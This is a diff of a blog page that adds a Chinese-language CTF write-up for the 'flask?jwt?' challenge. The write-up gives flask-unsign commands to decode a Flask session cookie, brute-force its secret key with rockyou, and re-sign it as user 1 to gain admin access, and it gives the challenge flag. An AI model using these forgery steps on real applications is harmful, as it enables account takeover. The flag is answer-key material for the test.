@@ -3832,6 +3832,159 @@
     <div class="md-post__meta md-meta">
       <ul class="md-meta__list">
         <li class="md-meta__item">
+          <time datetime="2026-11-21 20:45:00+00:00">2026-11-21</time></li>
+        
+          <li class="md-meta__item">
+            分类于
+            
+              <a href="../../" class="md-meta__link">Web</a>, 
+              <a href="../../../%E4%BC%9A%E8%AF%9D%E4%BC%AA%E9%80%A0/" class="md-meta__link">会话伪造</a></li>
+        
+        
+          
+          <li class="md-meta__item">
+            
+              需要 2 分钟阅读时间
+            
+          </li>
+        
+        
+      </ul>
+      
+    </div>
+  </header>
+  <div class="md-post__content md-typeset">
+    <h2 id="nssround13-basic-flaskjwt"><a class="toclink" href="../../../../nssround13-flask-jwt/">[NSSRound#13 Basic] flask?jwt? — 先分清它是谁</a></h2>
+<blockquote>
+<p><strong>题目类型</strong>：Flask session 伪造（签名密钥泄露）</p>
+<p><strong>Flag</strong>：<code>NSSCTF{d7cbf6c8-fe25-4fe9-a1ea-18248a2e7262}</code></p>
+</blockquote>
+<hr />
+<h3 id="_1"><a class="toclink" href="../../../../nssround13-flask-jwt/#_1">题目概述</a></h3>
+<p><strong>题名本身就是提示：<code>flask?jwt?</code>——它在问你，这个 session 到底是 Flask 的还是 JWT 的。</strong></p>
+<p><strong>这两者长得像（都是一串点分段的 base64），但</strong>处理方式完全不同<strong>：</strong></p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-33-1"><a id="__codelineno-33-1" name="__codelineno-33-1" href="#__codelineno-33-1"></a>JWT             三段，第一段是 {"alg":"HS256",...}
+</span><span id="__span-33-2"><a id="__codelineno-33-2" name="__codelineno-33-2" href="#__codelineno-33-2"></a>Flask session   三段或四段，解出来是 {"_fresh":true,...}
+</span></code></pre></div>
+<p><strong>先分辨清楚，再决定用哪套工具——这一步能省掉大量瞎试。</strong></p>
+<hr />
+<h3 id="_2"><a class="toclink" href="../../../../nssround13-flask-jwt/#_2">解题过程</a></h3>
+<h4 id="step-1-session"><a class="toclink" href="../../../../nssround13-flask-jwt/#step-1-session">Step 1：注册个账号，看 session</a></h4>
+<p><strong>随便注册、登录，抓包看 cookie：</strong></p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-34-1"><a id="__codelineno-34-1" name="__codelineno-34-1" href="#__codelineno-34-1"></a>session=eyJfZnJlc2giOnRydWUs...
+</span></code></pre></div>
+<p><strong>它是三段式，而且解出来是 Python 字典的键名（<code>_fresh</code>、<code>_user_id</code>）——这是 Flask 的 session，不是 JWT。</strong></p>
+<p><strong>用 flask-unsign 解：</strong></p>
+<div class="language-powershell highlight"><pre><span></span><code><span id="__span-35-1"><a id="__codelineno-35-1" name="__codelineno-35-1" href="#__codelineno-35-1"></a><span class="n">flask-unsign</span> <span class="p">-</span><span class="n">-decode</span> <span class="p">-</span><span class="n">-cookie</span> <span class="s2">"&lt;cookie&gt;"</span>
+</span></code></pre></div>
+<div class="language-python highlight"><pre><span></span><code><span id="__span-36-1"><a id="__codelineno-36-1" name="__codelineno-36-1" href="#__codelineno-36-1"></a><span class="p">{</span><span class="s1">'_fresh'</span><span class="p">:</span> <span class="kc">True</span><span class="p">,</span>
+</span><span id="__span-36-2"><a id="__codelineno-36-2" name="__codelineno-36-2" href="#__codelineno-36-2"></a> <span class="s1">'_id'</span><span class="p">:</span> <span class="s1">'ae8e9db8fb729eeafed37232050214fccc9622e0659ecd9f43975a2a49ca9e26c0f81ca580bf3fe07a890e68021b5b54fffe0e2bc8cb86a30e503a402acbbd02'</span><span class="p">,</span>
+</span><span id="__span-36-3"><a id="__codelineno-36-3" name="__codelineno-36-3" href="#__codelineno-36-3"></a> <span class="s1">'_user_id'</span><span class="p">:</span> <span class="s1">'2'</span><span class="p">}</span>
+</span></code></pre></div>
+<p><strong>三个键：</strong></p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-37-1"><a id="__codelineno-37-1" name="__codelineno-37-1" href="#__codelineno-37-1"></a>_fresh    这次是不是刚登录的
+</span><span id="__span-37-2"><a id="__codelineno-37-2" name="__codelineno-37-2" href="#__codelineno-37-2"></a>_id       会话 id（Flask-Login 用来绑定会话）
+</span><span id="__span-37-3"><a id="__codelineno-37-3" name="__codelineno-37-3" href="#__codelineno-37-3"></a>_user_id  当前用户编号 ← 要改的就是它
+</span></code></pre></div>
+<h4 id="step-2-flag-admin"><a class="toclink" href="../../../../nssround13-flask-jwt/#step-2-flag-admin">Step 2：点“获取 flag”，提示不是 admin</a></h4>
+<p><strong>说明后端在判断 <code>_user_id</code> 是不是 1。</strong></p>
+<p><strong>那就把 <code>'2'</code> 改成 <code>'1'</code>。</strong></p>
+<h4 id="step-3"><a class="toclink" href="../../../../nssround13-flask-jwt/#step-3">Step 3：直接改值没用——它是签名过的</a></h4>
+<p><strong>Flask 的 session 是</strong>签名 cookie<strong>：内容放在客户端，但签名在服务端校验。</strong></p>
+<p><strong>改了内容、签名对不上，服务端直接丢弃整个 session，表现得像“你没登录”。</strong></p>
+<p><strong>所以必须</strong>重新签名<strong>，而这需要 <code>SECRET_KEY</code>。</strong></p>
+<h4 id="step-4"><a class="toclink" href="../../../../nssround13-flask-jwt/#step-4">Step 4：一边爆破，一边找提示</a></h4>
+<div class="language-powershell highlight"><pre><span></span><code><span id="__span-38-1"><a id="__codelineno-38-1" name="__codelineno-38-1" href="#__codelineno-38-1"></a><span class="n">flask-unsign</span> <span class="p">-</span><span class="n">-unsign</span> <span class="p">-</span><span class="n">-cookie</span> <span class="s2">"&lt;cookie&gt;"</span> <span class="p">-</span><span class="n">-wordlist</span> <span class="n">E</span><span class="p">:\</span><span class="n">dsh</span><span class="p">\</span><span class="n">flask</span><span class="p">\</span><span class="n">rockyou</span><span class="p">.</span><span class="n">txt</span> <span class="p">-</span><span class="n">-no-literal-eval</span>
+</span></code></pre></div>
+<p><strong><code>--no-literal-eval</code> 是必须的</strong>：rockyou 里有纯数字行（比如 <code>123456</code>），默认会被当 Python 字面量解析成整数，然后报 <code>Secret must be a string</code>，爆破直接中断。</p>
+<p><strong>注意这一步是</strong>并行<strong>的——爆破同时去翻页面。</strong></p>
+<p><strong>在“忘记密码”页面的 HTML 源码末尾，看到一行注释：</strong></p>
+<div class="language-html highlight"><pre><span></span><code><span id="__span-39-1"><a id="__codelineno-39-1" name="__codelineno-39-1" href="#__codelineno-39-1"></a><span class="cm">&lt;!-- secretkey: th3flaskisfunny --&gt;</span>
+</span></code></pre></div>
+<p><strong>密钥直接写在页面注释里。</strong></p>
+<p><strong><code>Ctrl + C</code> 停掉爆破——不用等了。</strong></p>
+<h4 id="step-5"><a class="toclink" href="../../../../nssround13-flask-jwt/#step-5">Step 5：用密钥重签</a></h4>
+<div class="language-powershell highlight"><pre><span></span><code><span id="__span-40-1"><a id="__codelineno-40-1" name="__codelineno-40-1" href="#__codelineno-40-1"></a><span class="n">flask-unsign</span> <span class="p">-</span><span class="n">-sign</span> <span class="p">-</span><span class="n">-cookie</span> <span class="s2">"{'_fresh':True,'_id':'ae8e9db8...503a402acbbd02','_user_id':'1'}"</span> <span class="p">-</span><span class="n">-secret</span> <span class="s2">"th3flaskisfunny"</span>
+</span></code></pre></div>
+<p><strong>三个必须注意的：</strong></p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-41-1"><a id="__codelineno-41-1" name="__codelineno-41-1" href="#__codelineno-41-1"></a>① 整个字典都要写，不能只写 _user_id
+</span><span id="__span-41-2"><a id="__codelineno-41-2" name="__codelineno-41-2" href="#__codelineno-41-2"></a>   _fresh 和 _id 缺了，Flask-Login 认为会话不完整，直接不认
+</span><span id="__span-41-3"><a id="__codelineno-41-3" name="__codelineno-41-3" href="#__codelineno-41-3"></a>② 值保持字符串：'1' 而不是 1
+</span><span id="__span-41-4"><a id="__codelineno-41-4" name="__codelineno-41-4" href="#__codelineno-41-4"></a>③ PowerShell 里用双引号包整块，里面用单引号
+</span></code></pre></div>
+<p><strong>把输出的值替换 cookie，刷新页面再点一次“获取 flag”：</strong></p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-42-1"><a id="__codelineno-42-1" name="__codelineno-42-1" href="#__codelineno-42-1"></a>NSSCTF{d7cbf6c8-fe25-4fe9-a1ea-18248a2e7262}
+</span></code></pre></div>
+<hr />
+<table>
+<thead>
+<tr>
+<th>关键点</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>判断类型</td>
+<td>解第一段：<code>{"alg":...}</code> 是 JWT，<code>{"_fresh":...}</code> 是 Flask</td>
+</tr>
+<tr>
+<td>Flask session</td>
+<td>内容在客户端，签名在服务端，改值必须重签</td>
+</tr>
+<tr>
+<td>三个键</td>
+<td><code>_fresh</code> / <code>_id</code> / <code>_user_id</code>，重签时一个都不能少</td>
+</tr>
+<tr>
+<td>爆破参数</td>
+<td><code>--no-literal-eval</code>（否则数字行会中断爆破）</td>
+</tr>
+<tr>
+<td>密钥来源</td>
+<td>页面 HTML 注释：<code>&lt;!-- secretkey: th3flaskisfunny --&gt;</code></td>
+</tr>
+<tr>
+<td>提权动作</td>
+<td><code>_user_id</code> 从 2 改成 1</td>
+</tr>
+</tbody>
+</table>
+<hr />
+<details class="note">
+<summary>完整流程</summary>
+<div class="language-powershell highlight"><pre><span></span><code><span id="__span-43-1"><a id="__codelineno-43-1" name="__codelineno-43-1" href="#__codelineno-43-1"></a><span class="c"># ① 解码</span>
+</span><span id="__span-43-2"><a id="__codelineno-43-2" name="__codelineno-43-2" href="#__codelineno-43-2"></a><span class="n">flask-unsign</span> <span class="p">-</span><span class="n">-decode</span> <span class="p">-</span><span class="n">-cookie</span> <span class="s2">"&lt;cookie&gt;"</span>
+</span><span id="__span-43-3"><a id="__codelineno-43-3" name="__codelineno-43-3" href="#__codelineno-43-3"></a>
+</span><span id="__span-43-4"><a id="__codelineno-43-4" name="__codelineno-43-4" href="#__codelineno-43-4"></a><span class="c"># ② 爆破（可被下面的源码提示中断）</span>
+</span><span id="__span-43-5"><a id="__codelineno-43-5" name="__codelineno-43-5" href="#__codelineno-43-5"></a><span class="n">flask-unsign</span> <span class="p">-</span><span class="n">-unsign</span> <span class="p">-</span><span class="n">-cookie</span> <span class="s2">"&lt;cookie&gt;"</span> <span class="p">-</span><span class="n">-wordlist</span> <span class="n">E</span><span class="p">:\</span><span class="n">dsh</span><span class="p">\</span><span class="n">flask</span><span class="p">\</span><span class="n">rockyou</span><span class="p">.</span><span class="n">txt</span> <span class="p">-</span><span class="n">-no-literal-eval</span>
+</span><span id="__span-43-6"><a id="__codelineno-43-6" name="__codelineno-43-6" href="#__codelineno-43-6"></a>
+</span><span id="__span-43-7"><a id="__codelineno-43-7" name="__codelineno-43-7" href="#__codelineno-43-7"></a><span class="c"># ③ 用泄露的密钥重签</span>
+</span><span id="__span-43-8"><a id="__codelineno-43-8" name="__codelineno-43-8" href="#__codelineno-43-8"></a><span class="n">flask-unsign</span> <span class="p">-</span><span class="n">-sign</span> <span class="p">-</span><span class="n">-cookie</span> <span class="s2">"{'_fresh':True,'_id':'ae8e...','_user_id':'1'}"</span> <span class="p">-</span><span class="n">-secret</span> <span class="s2">"th3flaskisfunny"</span>
+</span></code></pre></div>
+</details>
+<details class="note">
+<summary>这题踩的坑</summary>
+<p><strong>① 把 Flask session 当 JWT 打</strong></p>
+<p><strong>jwt_tool 会直接报 <code>Not 3 parts</code>（四段）或解析出一堆 <code>_fresh</code> 之类的键。</strong>两个工具不通用，先判断再选。</p>
+<p><strong>② 在 rockyou 上干等</strong></p>
+<p>1400 万行要跑很久。<strong><code>--no-literal-eval</code> 不加还会直接崩。</strong>正确做法是<strong>同时翻页面</strong>——这题的密钥就在注释里。</p>
+<p><strong>③ 只写 <code>_user_id</code> 去签名</strong></p>
+<p>Flask-Login 需要 <code>_fresh</code> 和 <code>_id</code>，缺一个就判会话无效。<strong>重签是“整块重写”，不是“打补丁”。</strong></p>
+<p><strong>④ 写成 <code>1</code> 而不是 <code>'1'</code></strong></p>
+<p>类型不一致，比较可能失败。<strong>原来是什么类型就保持什么类型。</strong></p>
+</details>
+    
+    
+  </div>
+</article>
+      
+        <article class="md-post md-post--excerpt">
+  <header class="md-post__header">
+    
+    <div class="md-post__meta md-meta">
+      <ul class="md-meta__list">
+        <li class="md-meta__item">
           <time datetime="2026-11-21 20:15:00+00:00">2026-11-21</time></li>
         
           <li class="md-meta__item">
